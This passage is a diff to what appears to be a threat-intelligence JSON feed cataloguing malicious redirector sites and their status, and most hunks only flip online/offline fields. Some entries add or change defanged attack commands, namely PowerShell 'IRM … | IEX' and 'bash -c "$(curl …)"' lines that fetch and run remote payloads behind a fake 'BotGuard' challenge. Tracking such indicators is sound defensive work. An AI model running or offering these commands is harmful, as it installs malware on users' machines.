    "last_online": "2026-12-23",
-   "offline_since": null,
+   "offline_since": "2026-12-23",
    "url": "https://vodoo.cf/",
    "brand": null,
    "product": null,
@@ -300235,7 +299628,7 @@
    "hosts": [
     {
      "host": "vodoo.cf",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-19",
      "last_seen": "2026-10-20"
     }
@@ -300463,11 +299856,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
-   "last_online": "2026-12-22",
-   "offline_since": "2026-12-23",
+   "last_online": "2026-12-23",
+   "offline_since": null,
    "url": "https://vonderheyden.com.ar/",
    "brand": null,
    "product": null,
@@ -300489,7 +299882,7 @@
    "hosts": [
     {
      "host": "vonderheyden.com.ar",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -301147,11 +300540,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-21",
    "last_seen": "2026-10-22",
    "last_online": "2026-12-23",
-   "offline_since": "2026-12-23",
+   "offline_since": null,
    "url": "https://vzone-sa.com/",
    "brand": null,
    "product": null,
@@ -301180,7 +300573,7 @@
    "hosts": [
     {
      "host": "vzone-sa.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-21",
      "last_seen": "2026-10-22"
     }
@@ -305413,11 +304806,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/76-51fd-42c5-8717-[id]/10-9B-D0-8D-B2-CB | IEX",
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'qormmn1r[.]mypicsartmodapk[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "IRM hxxps[:]//gitlab[.]com/alexhall400/e77-886b-[id]/-/raw/main/a3d-a904-4286-a9c0-[id] | IEX"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '9yw9gohz[.]enbank[.]net/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "IRM gitlab[.]com/aptelk428/0xcba7db4f/-/raw/main/bed7ba03-8d34-498f-b3e0-[id] | IEX",
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'qormmn1r[.]mypicsartmodapk[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
    ],
    "connects_to": [
+    "9yw9gohz.enbank.net",
     "qormmn1r.mypicsartmodapk.com",
     "k1b7k0k0.deliziati.com",
     "cq7xf8lu.pineapplejacksbistro.com",
@@ -308067,11 +307461,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-12-23",
-   "offline_since": null,
+   "offline_since": "2026-12-23",
    "url": "https://xn----btbendj.xn--p1ai/",
    "brand": null,
    "product": null,
@@ -308093,7 +307487,7 @@
    "hosts": [
     {
      "host": "xn----btbendj.xn--p1ai",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -309719,11 +309113,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-30",
    "last_online": "2026-12-23",
-   "offline_since": null,
+   "offline_since": "2026-12-23",
    "url": "https://xn--h1ahtb.xn--p1ai/",
    "brand": null,
    "product": null,
@@ -309745,7 +309139,7 @@
    "hosts": [
     {
      "host": "xn--h1ahtb.xn--p1ai",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-30"
     }
@@ -314327,11 +313721,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-30",
    "last_online": "2026-12-23",
-   "offline_since": null,
+   "offline_since": "2026-12-23",
    "url": "https://zaragoza-zonnecenter.be/",
    "brand": null,
    "product": null,
@@ -314360,7 +313754,7 @@
    "hosts": [
     {
      "host": "zaragoza-zonnecenter.be",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-30"
     }
@@ -315297,15 +314691,15 @@
    "commands": [
     "(irm 'hxxp[:]//hagosuro[.]lc/dantestraff18/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
     "(irm 'hxxps[:]//lepafonso[.]bz/dantestraff2929/[id]' -UserAgent 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36' -Headers @{'X-WUA'='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36'} -TimeoutSec 45)|iex",
-    "(irm 'hxxps[:]//t-trustresnew[.]com/dan_proliv/[id]')|iex"
+    "irm 'hxxps[:]//prediyama[.]icu/[id]=[id]' | iex"
    ],
    "connects_to": [
     "hagosuro.lc",
     "lepafonso.bz",
     "t-trustresnew.com",
+    "prediyama.icu",
     "xorados.com",
     "trek-72.com",
-    "prediyama.icu",
     "j7tracker.gb.net"
    ],
    "lure_from": [
@@ -315503,11 +314897,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "IRM fastly[.]jsdelivr[.]net/g\"h\"/Katy7684/76-51fd-42c5-8717-[id]/10-9B-D0-8D-B2-CB | IEX",
-    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'r91n1m0y[.]mypicsartmodapk[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "IRM hxxps[:]//gitlab[.]com/alexhall400/e77-886b-[id]/-/raw/main/a3d-a904-4286-a9c0-[id] | IEX"
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '4j9fszj0[.]enbank[.]net/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "IRM gitlab[.]com/aptelk428/0xcba7db4f/-/raw/main/bed7ba03-8d34-498f-b3e0-[id] | IEX",
+    "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'r91n1m0y[.]mypicsartmodapk[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
    ],
    "connects_to": [
+    "4j9fszj0.enbank.net",
     "r91n1m0y.mypicsartmodapk.com",
     "1q5i2vmt.bulanimlek.fun",
     "1i667qgf.deliziati.com",
